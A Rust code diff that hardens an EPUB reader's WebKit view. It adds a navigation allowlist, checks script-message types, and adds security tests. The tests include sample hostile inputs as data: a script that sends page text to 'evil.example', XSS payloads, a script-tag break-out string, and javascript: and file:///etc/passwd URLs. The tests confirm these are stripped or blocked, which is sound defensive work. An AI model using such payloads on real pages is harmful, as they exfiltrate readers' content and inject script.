@@ -180,10 +180,45 @@ define_class!(
         #[unsafe(method(webView:stopURLSchemeTask:))]
         fn stop_task(&self, _web: &AnyObject, _task: &AnyObject) {}
 
+        #[unsafe(method(webView:decidePolicyForNavigationAction:decisionHandler:))]
+        fn decide_navigation(
+            &self,
+            _web: &AnyObject,
+            action: &AnyObject,
+            decision_handler: &block2::DynBlock<dyn Fn(isize)>,
+        ) {
+            const WK_NAVIGATION_ACTION_POLICY_CANCEL: isize = 0;
+            const WK_NAVIGATION_ACTION_POLICY_ALLOW: isize = 1;
+            let allowed = unsafe {
+                let req: Option<Retained<AnyObject>> = msg_send![action, request];
+                req.and_then(|r| {
+                    let url: Option<Retained<objc2_foundation::NSURL>> = msg_send![&r, URL];
+                    url.and_then(|u| u.absoluteString().map(|s| s.to_string()))
+                })
+                .is_some_and(|url| crate::web::is_allowed_epub_navigation_url(&url))
+            };
+            decision_handler.call((if allowed {
+                WK_NAVIGATION_ACTION_POLICY_ALLOW
+            } else {
+                WK_NAVIGATION_ACTION_POLICY_CANCEL
+            },));
+        }
+
         #[unsafe(method(userContentController:didReceiveScriptMessage:))]
         fn message(&self, controller: &AnyObject, message: &AnyObject) {
             let _ = controller;
-            let body: Retained<NSString> = unsafe { msg_send![message, body] };
+            let raw_body: Option<Retained<AnyObject>> = unsafe { msg_send![message, body] };
+            let Some(raw_body) = raw_body else {
+                return;
+            };
+            let is_nsstring: bool = unsafe {
+                msg_send![&raw_body, isKindOfClass: <objc2_foundation::NSString as objc2::ClassType>::class()]
+            };
+            if !is_nsstring {
+                tracing::warn!("ignoring non-NSString WKScriptMessage body from untrusted EPUB");
+                return;
+            }
+            let body: Retained<NSString> = unsafe { Retained::cast_unchecked(raw_body) };
             let text = body.to_string();
             if let Ok(value) = serde_json::from_str::<serde_json::Value>(&text) {
                 if value["kind"] == "breaks" {
@@ -519,10 +554,12 @@ pub(super) fn note_selection(inbox: &mut Inbox, value: &serde_json::Value) {
 }
 
 pub(crate) fn write_inbox(inbox: &Inbox, href: &str) {
+    if !crate::verify_session::ipc_enabled() {
+        return;
+    }
     if inbox.open_ms.is_none() && inbox.pages.is_none() && inbox.anchor.is_none() {
         return;
     }
-    let _ = std::fs::create_dir_all(crate::verify_session::ipc_dir());
     // The two footer band fields are inserted after the macro. One more key
     // inside json! pushes serde_json past the crate recursion limit.
     let mut body = serde_json::json!({
@@ -574,4 +611,44 @@ pub(crate) fn write_inbox(inbox: &Inbox, href: &str) {
         "webkit.json",
         serde_json::to_string_pretty(&body).unwrap_or_default(),
     );
+}
+
+#[cfg(test)]
+mod security_tests {
+    use crate::web::{
+        build_epub_csp_meta, escape_inline_script_json, is_allowed_epub_navigation_url,
+        strip_untrusted_scripts,
+    };
+
+    #[test]
+    fn epub_csp_script_strip_json_escape_and_navigation_allowlist_block_untrusted_js() {
+        let nonce = "deadbeef01234567";
+        let meta = build_epub_csp_meta(nonce);
+        assert!(meta.contains("default-src 'none'"), "{meta}");
+        assert!(
+            meta.contains("script-src 'nonce-deadbeef01234567'"),
+            "{meta}"
+        );
+
+        let malicious = "<html><body><p>Hello</p><script>fetch('https://evil.example/?x='+document.body.innerText)</script><SCRIPT type=\"text/javascript\">alert(1)</SCRIPT><p>World</p></body></html>";
+        let stripped = strip_untrusted_scripts(malicious);
+        assert!(!stripped.contains("fetch("), "{stripped}");
+        assert!(!stripped.contains("alert(1)"), "{stripped}");
+        assert!(stripped.contains("<p>Hello</p>"), "{stripped}");
+        assert!(stripped.contains("<p>World</p>"), "{stripped}");
+
+        let escaped = escape_inline_script_json(r#""</script><script>evil()</script><!--x""#);
+        assert!(!escaped.contains("</script>"), "{escaped}");
+        assert!(escaped.contains("<\\/script>"), "{escaped}");
+        assert!(!escaped.contains("<!--"), "{escaped}");
+
+        assert!(is_allowed_epub_navigation_url("epub://book/ch1.xhtml"));
+        assert!(is_allowed_epub_navigation_url("about:blank"));
+        assert!(!is_allowed_epub_navigation_url(
+            "https://evil.example/exfil"
+        ));
+        assert!(!is_allowed_epub_navigation_url("http://127.0.0.1:8080/"));
+        assert!(!is_allowed_epub_navigation_url("javascript:alert(1)"));
+        assert!(!is_allowed_epub_navigation_url("file:///etc/passwd"));
+    }
 }
